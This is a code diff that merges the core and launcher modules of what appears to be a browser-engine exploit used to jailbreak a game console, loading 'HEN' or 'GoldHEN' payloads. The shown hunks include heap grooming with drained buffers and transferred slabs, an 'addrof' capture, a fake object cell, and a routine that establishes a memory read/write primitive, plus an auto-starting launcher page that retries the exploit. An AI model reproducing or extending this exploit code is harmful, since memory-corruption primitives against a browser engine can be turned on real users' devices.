@@ -1,4 +1,5 @@
-//#region core
+/* Merged core.js + launch.js into core-launch.js */
+
 let DRAIN_COUNT = 512;
 const AUTO_RETRY_DELAY_MS = 50;
 
@@ -204,7 +205,7 @@ let attemptNumber = 0;
 let attemptCeiling = 0;
 let keepIndex = 0;
 let stopped = false;
-let coreKeepAlive = null;
+let keepAlive = null;
 let onEvent = null;
 let criticalBarrier = null;
 let settleResolve = null;
@@ -512,7 +513,7 @@ function releaseAttemptAllocations() {
   capturedString = null;
   capturedWords = null;
   predecessorWords = null;
-  coreKeepAlive = null;
+  keepAlive = null;
   try {
     history.replaceState(null, "");
   } catch {}
@@ -621,7 +622,7 @@ function resetAttemptState() {
   hostAddress = NaN;
   fakeAddress = NaN;
   predecessorWords = null;
-  coreKeepAlive = new Array(DRAIN_COUNT + 3);
+  keepAlive = new Array(DRAIN_COUNT + 3);
   keepIndex = 0;
   pointerLow = 0;
   pointerHigh = 0;
@@ -670,9 +671,10 @@ function startAttempt() {
     attemptPersisted =
       sessionStorage.getItem(attemptKey) === String(attemptNumber);
   } catch {}
+  const maxLabel = attemptCeiling > 0 ? `${attemptNumber}/${attemptCeiling}` : `${attemptNumber}`;
   emit(
     "ATTEMPT-START",
-    `attempt-persisted=${attemptPersisted}` +
+    `attempt=${maxLabel}-attempt-persisted=${attemptPersisted}` +
       `-capture-ms=${CAPTURE_DELAY_MS}-compose-ms=${COMPOSE_DELAY_MS}`,
   );
   try {
@@ -835,7 +837,6 @@ function runAddrofCapture() {
       capturedWords[i] = capturedString.charCodeAt(7 + i);
 
     capturedString = null;
-
     captureState = 1;
   } catch (error) {
     captureError = error;
@@ -1196,7 +1197,7 @@ function runGroomAndLoad() {
     channel.port2.close();
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
-      coreKeepAlive[keepIndex++] = buffer(DRAIN_SIZE);
+      keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
 
     let slab = buffer(SLAB_SIZE);
     channel.port1.postMessage(0, [slab]);
@@ -1211,9 +1212,9 @@ function runGroomAndLoad() {
     const finalHole = buffer(FINAL_HOLE_SIZE);
 
     fillRawCellPointers(predecessor, fakeAddress);
-    coreKeepAlive[keepIndex++] = separator;
-    coreKeepAlive[keepIndex++] = guard;
-    coreKeepAlive[keepIndex++] = predecessor;
+    keepAlive[keepIndex++] = separator;
+    keepAlive[keepIndex++] = guard;
+    keepAlive[keepIndex++] = predecessor;
     emit(
       "PREDECESSOR-FILLED",
       `qwords=${PREDECESSOR_SIZE / 8}` + `-fake=${hex(fakeAddress)}`,
@@ -1534,12 +1535,10 @@ function buildCarrier() {
         throw new Error("core.restore: carrier is no longer live");
       restoreCarrier(liveCandidate);
     },
-
     get view() {
       return rwView;
     },
     windowBytes: RW_BUFFER_SIZE,
-
     holder: targetHolder,
     holderAddress: targetAddress,
     leakSlotOffset: LEAK_SLOT_OFFSET,
@@ -1550,19 +1549,15 @@ function buildCarrier() {
     clearLeakSlot() {
       targetHolder.q2 = markerObjectA;
     },
-
     anchorObject: markerObjectA,
     anchorObjectAddress: markerAAddress,
     textarea: anchorElement,
     textareaAddress: anchorElementAddress,
-
     profile,
     attempts: attemptNumber,
     validate: plausibleAddress,
-
     hostAddress,
     fakeAddress,
-
     assertHome() {
       if (
         liveCandidate === null ||
@@ -1578,7 +1573,7 @@ function buildCarrier() {
   };
 }
 
-function establishPrimitive(options) {
+export function establishPrimitive(options) {
   const opts = options || {};
 
   if (fakeReleased)
@@ -1640,7 +1635,7 @@ const RELEASED_BINDINGS = [
   "keepAlive",
 ];
 
-function releaseFakeCell() {
+export function releaseFakeCell() {
   const report = {
     released: RELEASED_BINDINGS.slice(),
     alreadyReleased: fakeReleased,
@@ -1665,7 +1660,7 @@ function releaseFakeCell() {
   outerGraph = null;
   fillerGraph = null;
   referenceTarget = null;
-  coreKeepAlive = null;
+  keepAlive = null;
 
   try {
     history.replaceState(null, "");
@@ -1680,226 +1675,365 @@ function releaseFakeCell() {
   return report;
 }
 
-function fakeCellReleased() {
+export function fakeCellReleased() {
   return fakeReleased;
 }
 
-function carrierHeaderCopy() {
+export function carrierHeaderCopy() {
   return rwHeader.slice(0, CELL_BYTES);
 }
 
-function carrierHomeVector() {
+export function carrierHomeVector() {
   return rwOriginalVector;
 }
 
-globalThis.establishPrimitive = establishPrimitive;
-globalThis.releaseFakeCell = releaseFakeCell;
-globalThis.fakeCellReleased = fakeCellReleased;
-globalThis.carrierHeaderCopy = carrierHeaderCopy;
-globalThis.carrierHomeVector = carrierHomeVector;
-//#endregion
+/* ----------------------------------------------------- launch + runner */
 
-//#region launch
-var TARGET = {
+const TARGET = {
   hen: "log=1&afterglow=run&payload=hen.bin",
   goldhen: "log=1&afterglow=run&mode=goldhen",
 };
 
-var AUTOSTART_SECONDS = 5;
-var STORE_KEY = "afterglow.choice";
+const AUTOSTART_SECONDS = 5;
+const STORE_KEY = "afterglow.choice";
+const SWAP_KEY = "afterglow.swapped";
+const CACHE_WAIT_MS = 4000;
 
-var form = document.getElementById("pick");
-var autoBox = document.getElementById("auto");
-var countEl = document.getElementById("count");
-var cacheEl = document.getElementById("cache");
-var ticker = null;
-var waitingForCache = false;
-var launchCacheTimer = null;
-var gone = false;
-
-var CACHE_WAIT_MS = 4000;
-
-var appCache = (function () {
-  try { return window.applicationCache || null; } catch (e) { return null; }
-})();
-
-function cacheBusy() {
-  if (!appCache) return false;
+function uiLog(line, cls) {
+  const msg = String(line);
   try {
-    return appCache.status === appCache.CHECKING
-        || appCache.status === appCache.DOWNLOADING;
-  } catch (e) {
-    return false;
+    console.log("[core-launch]", msg);
+  } catch (_) {}
+  if (typeof document === "undefined") return;
+  const out = document.getElementById("out");
+  if (out) {
+    const row = document.createElement("div");
+    if (cls) row.className = cls;
+    row.textContent = msg;
+    out.appendChild(row);
+    out.scrollTop = out.scrollHeight;
   }
 }
 
-var SWAP_KEY = "afterglow.swapped";
+function uiState(text, cls, tag, pct) {
+  if (typeof document === "undefined") return;
+  const msgEl = document.getElementById("msg");
+  const stEl = document.getElementById("state");
+  const tagEl = document.getElementById("spgmStatusTag");
+  const barEl = document.getElementById("spgmBar");
 
-function swapAndReload() {
-  var last = 0;
-  try { last = parseInt(sessionStorage.getItem(SWAP_KEY) || "0", 10) || 0; } catch (e) {}
-  if (Date.now() - last < 10000) return false;
-  try { sessionStorage.setItem(SWAP_KEY, String(Date.now())); } catch (e) {}
-  try { appCache.swapCache(); } catch (e) {}
-  location.reload();
-  return true;
-}
-
-function cacheNote() {
-  if (!cacheEl) return;
-  if (!appCache) { cacheEl.textContent = ""; return; }
-  var text = "";
-  try {
-    if (appCache.status === appCache.CHECKING) text = "checking for updates";
-    else if (appCache.status === appCache.DOWNLOADING) text = "loading files - hold on";
-    else if (appCache.status === appCache.UPDATEREADY) text = "newer version cached - reloading";
-    else if (appCache.status === appCache.OBSOLETE) text = "the cache was dropped - the server answers directly";
-  } catch (e) {}
-  cacheEl.textContent = text;
-}
-
-function cacheChanged() {
-  cacheNote();
-  try {
-    if (appCache && appCache.status === appCache.UPDATEREADY) {
-      stopClock();
-      cacheNote();
-      if (swapAndReload()) return;
+  if (msgEl) {
+    msgEl.textContent = text;
+    msgEl.className = cls || "";
+  }
+  if (stEl) stEl.textContent = text;
+  if (tagEl && tag) tagEl.textContent = tag;
+  if (barEl && typeof pct === "number") {
+    barEl.style.width = Math.max(5, Math.min(100, pct)) + "%";
+  }
+  if (document.body) {
+    if (cls === "ok") {
+      document.body.classList.remove("fail");
+      document.body.classList.add("done");
+    } else if (cls === "bad") {
+      document.body.classList.remove("done");
+      document.body.classList.add("fail");
     }
-  } catch (e) {}
-  if (waitingForCache && !cacheBusy()) {
-    waitingForCache = false;
-    start();
   }
 }
 
-if (appCache) {
-  var events = ["checking", "downloading", "progress", "cached", "noupdate",
-                "updateready", "error", "obsolete"];
-  for (var e = 0; e < events.length; e++) {
-    try { appCache.addEventListener(events[e], cacheChanged, false); } catch (err) {}
-  }
-}
+export async function runLaunchCore(opts = {}) {
+  const maxAttempts =
+    typeof opts.maxAttempts === "number" && opts.maxAttempts > 0
+      ? opts.maxAttempts
+      : 12;
 
-function remember() {
-  if (!form || !autoBox) return;
+  uiState("Attempt 1/" + maxAttempts + "...", "warn", "ATTEMPT 1/" + maxAttempts, 20);
+  uiLog("Attempt 1/" + maxAttempts + " -- starting establishPrimitive");
+
   try {
-    localStorage.setItem(
-      STORE_KEY,
-      JSON.stringify({ payload: picked(), autostart: autoBox.checked }),
-    );
-  } catch (e) {}
-}
-
-function restore() {
-  if (!form) return;
-  var saved = null;
-  try {
-    saved = JSON.parse(localStorage.getItem(STORE_KEY) || "null");
-  } catch (e) {}
-  if (!saved) return;
-
-  if (saved.payload && TARGET[saved.payload]) {
-    var radio = form.querySelector(
-      'input[name="payload"][value="' + saved.payload + '"]',
-    );
-    if (radio) radio.checked = true;
-  }
-  if (autoBox && typeof saved.autostart === "boolean") autoBox.checked = saved.autostart;
-}
-
-function picked() {
-  if (!form) return "goldhen";
-  var radio = form.querySelector('input[name="payload"]:checked');
-  return radio ? radio.value : "goldhen";
-}
-
-function start() {
-  stopClock();
-  try {
-    if (appCache && appCache.status === appCache.UPDATEREADY) {
-      if (swapAndReload()) return;
-    }
-  } catch (e) {}
-  if (!offline() && cacheBusy()) {
-    waitingForCache = true;
-    if (countEl) countEl.textContent = "waiting for the cache";
-    cacheNote();
-    if (launchCacheTimer === null) {
-      launchCacheTimer = setTimeout(function () {
-        launchCacheTimer = null;
-        if (!gone) {
-          if (countEl) countEl.textContent = "cache did not answer - going anyway";
-          go();
+    const carrier = await establishPrimitive({
+      maxAttempts,
+      onEvent(tag, detail, att) {
+        const current = att || 1;
+        const pct = Math.min(90, Math.round((current / maxAttempts) * 85) + 10);
+        if (tag === "ATTEMPT-START") {
+          uiState(
+            "Attempt " + current + "/" + maxAttempts + "...",
+            "warn",
+            "ATTEMPT " + current + "/" + maxAttempts,
+            pct,
+          );
+          uiLog("Attempt " + current + "/" + maxAttempts + " (" + detail + ")");
+        } else if (tag === "AUTO-RETRY-SCHEDULED" || tag === "AUTO-RETRY-AFTER-FAILURE") {
+          uiLog("Attempt " + current + "/" + maxAttempts + " -> " + tag + " (" + detail + ")");
+        } else if (tag === "CORE-GIVE-UP") {
+          uiLog("Attempt " + current + "/" + maxAttempts + " -> give up (" + detail + ") -- apm", "bad");
+        } else if (tag === "READ-PRIMITIVE-PASS") {
+          uiLog("Attempt " + current + "/" + maxAttempts + " -> READ-PRIMITIVE-PASS", "ok");
+        } else {
+          uiLog("[" + tag + "] " + detail);
         }
-      }, CACHE_WAIT_MS);
+      },
+    });
+
+    uiState("done", "ok", "DONE", 100);
+    uiLog("done (attempts=" + carrier.attempts + ")", "ok");
+    return carrier;
+  } catch (err) {
+    const reason = err && err.message ? err.message : String(err);
+    uiState("apm (" + reason + ")", "bad", "APM", 100);
+    uiLog("apm -- " + reason, "bad");
+    return null;
+  }
+}
+
+function initLandingPage() {
+  if (typeof document === "undefined") return;
+
+  const form = document.getElementById("pick");
+  const autoBox = document.getElementById("auto");
+  const countEl = document.getElementById("count");
+  const cacheEl = document.getElementById("cache");
+
+  let ticker = null;
+  let waitingForCache = false;
+  let cacheTimer = null;
+  let gone = false;
+
+  const appCache = (function () {
+    try {
+      return window.applicationCache || null;
+    } catch (e) {
+      return null;
     }
-    return;
+  })();
+
+  function cacheBusy() {
+    if (!appCache) return false;
+    try {
+      return (
+        appCache.status === appCache.CHECKING ||
+        appCache.status === appCache.DOWNLOADING
+      );
+    } catch (e) {
+      return false;
+    }
   }
-  go();
-}
 
-function go() {
-  if (gone) return;
-  gone = true;
-  if (launchCacheTimer !== null) { clearTimeout(launchCacheTimer); launchCacheTimer = null; }
-  location.href = "jb.html?" + TARGET[picked()];
-}
-
-function offline() {
-  try { return navigator.onLine === false; } catch (e) { return false; }
-}
-
-function stopClock() {
-  if (ticker !== null) {
-    clearInterval(ticker);
-    ticker = null;
+  function swapAndReload() {
+    let last = 0;
+    try {
+      last = parseInt(sessionStorage.getItem(SWAP_KEY) || "0", 10) || 0;
+    } catch (e) {}
+    if (Date.now() - last < 10000) return false;
+    try {
+      sessionStorage.setItem(SWAP_KEY, String(Date.now()));
+    } catch (e) {}
+    try {
+      appCache.swapCache();
+    } catch (e) {}
+    location.reload();
+    return true;
   }
-  if (countEl) countEl.textContent = "";
-}
 
-function startClock() {
-  var left = AUTOSTART_SECONDS;
-  if (countEl) countEl.textContent = "starting in " + left + "s";
-  ticker = setInterval(function () {
-    left -= 1;
-    if (left <= 0) {
+  function cacheNote() {
+    if (!cacheEl) return;
+    if (!appCache) {
+      cacheEl.textContent = "";
+      return;
+    }
+    let text = "";
+    try {
+      if (appCache.status === appCache.CHECKING) text = "checking for updates";
+      else if (appCache.status === appCache.DOWNLOADING)
+        text = "loading files - hold on";
+      else if (appCache.status === appCache.UPDATEREADY)
+        text = "newer version cached - reloading";
+      else if (appCache.status === appCache.OBSOLETE)
+        text = "the cache was dropped - the server answers directly";
+    } catch (e) {}
+    cacheEl.textContent = text;
+  }
+
+  function stopClock() {
+    if (ticker !== null) {
+      clearInterval(ticker);
+      ticker = null;
+    }
+    if (countEl) countEl.textContent = "";
+  }
+
+  function offline() {
+    try {
+      return navigator.onLine === false;
+    } catch (e) {
+      return false;
+    }
+  }
+
+  function picked() {
+    if (!form) return "goldhen";
+    const radio = form.querySelector('input[name="payload"]:checked');
+    return radio ? radio.value : "goldhen";
+  }
+
+  function go() {
+    if (gone) return;
+    gone = true;
+    if (cacheTimer !== null) {
+      clearTimeout(cacheTimer);
+      cacheTimer = null;
+    }
+    const qs = TARGET[picked()] || TARGET.goldhen;
+    if (document.getElementById("out") || document.getElementById("msg")) {
+      runLaunchCore({ maxAttempts: 12 });
+      return;
+    }
+    location.href = "jb.html?" + qs;
+  }
+
+  function start() {
+    stopClock();
+    try {
+      if (appCache && appCache.status === appCache.UPDATEREADY) {
+        if (swapAndReload()) return;
+      }
+    } catch (e) {}
+
+    if (!offline() && cacheBusy()) {
+      waitingForCache = true;
+      if (countEl) countEl.textContent = "waiting for the cache";
+      cacheNote();
+      if (cacheTimer === null) {
+        cacheTimer = setTimeout(function () {
+          cacheTimer = null;
+          if (!gone) {
+            if (countEl) countEl.textContent = "cache did not answer - going anyway";
+            go();
+          }
+        }, CACHE_WAIT_MS);
+      }
+      return;
+    }
+    go();
+  }
+
+  function cacheChanged() {
+    cacheNote();
+    try {
+      if (appCache && appCache.status === appCache.UPDATEREADY) {
+        stopClock();
+        cacheNote();
+        if (swapAndReload()) return;
+      }
+    } catch (e) {}
+    if (waitingForCache && !cacheBusy()) {
+      waitingForCache = false;
       start();
-      return;
     }
+  }
+
+  function remember() {
+    try {
+      localStorage.setItem(
+        STORE_KEY,
+        JSON.stringify({
+          payload: picked(),
+          autostart: autoBox ? autoBox.checked : true,
+        }),
+      );
+    } catch (e) {}
+  }
+
+  function restore() {
+    if (!form) return;
+    let saved = null;
+    try {
+      saved = JSON.parse(localStorage.getItem(STORE_KEY) || "null");
+    } catch (e) {}
+    if (!saved) return;
+
+    if (saved.payload && TARGET[saved.payload]) {
+      const radio = form.querySelector(
+        'input[name="payload"][value="' + saved.payload + '"]',
+      );
+      if (radio) radio.checked = true;
+    }
+    if (autoBox && typeof saved.autostart === "boolean") {
+      autoBox.checked = saved.autostart;
+    }
+  }
+
+  function startClock() {
+    let left = AUTOSTART_SECONDS;
     if (countEl) countEl.textContent = "starting in " + left + "s";
-  }, 1000);
+    ticker = setInterval(function () {
+      left -= 1;
+      if (left <= 0) {
+        start();
+        return;
+      }
+      if (countEl) countEl.textContent = "starting in " + left + "s";
+    }, 1000);
+  }
+
+  if (appCache) {
+    const events = [
+      "checking",
+      "downloading",
+      "progress",
+      "cached",
+      "noupdate",
+      "updateready",
+      "error",
+      "obsolete",
+    ];
+    for (let e = 0; e < events.length; e++) {
+      try {
+        appCache.addEventListener(events[e], cacheChanged, false);
+      } catch (err) {}
+    }
+  }
+
+  if (form) {
+    form.addEventListener("submit", function (ev) {
+      ev.preventDefault();
+      start();
+    });
+
+    form.addEventListener("change", function (ev) {
+      remember();
+      if (autoBox && ev.target === autoBox) {
+        if (autoBox.checked) startClock();
+        else stopClock();
+        return;
+      }
+      if (ev.target && ev.target.name === "payload" && autoBox && autoBox.checked) {
+        stopClock();
+        startClock();
+      }
+    });
+  }
+
+  restore();
+  cacheNote();
+
+  if (autoBox && autoBox.checked) {
+    startClock();
+  } else if (document.getElementById("out") || document.getElementById("msg")) {
+    const q = new URLSearchParams(location.search);
+    if (q.get("afterglow") === "run" || q.get("autostart") === "1") {
+      runLaunchCore({ maxAttempts: 12 });
+    }
+  }
 }
 
-if (form) {
-  form.addEventListener("submit", function (ev) {
-    ev.preventDefault();
-    start();
-  });
-
-  form.addEventListener("change", function (ev) {
-    remember();
-    if (ev.target === autoBox) {
-      if (autoBox && autoBox.checked) startClock();
-      else stopClock();
-      return;
-    }
-    if (ev.target && ev.target.name === "payload" && autoBox && autoBox.checked) {
-      stopClock();
-      startClock();
-    }
-  });
+if (typeof window !== "undefined") {
+  window.runLaunchCore = runLaunchCore;
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", initLandingPage);
+  } else {
+    initLandingPage();
+  }
 }
-
-restore();
-cacheNote();
-if (autoBox && autoBox.checked) startClock();
-//#endregion
-
-export {
-  establishPrimitive,
-  releaseFakeCell,
-  fakeCellReleased,
-  carrierHeaderCopy,
-  carrierHomeVector,
-};
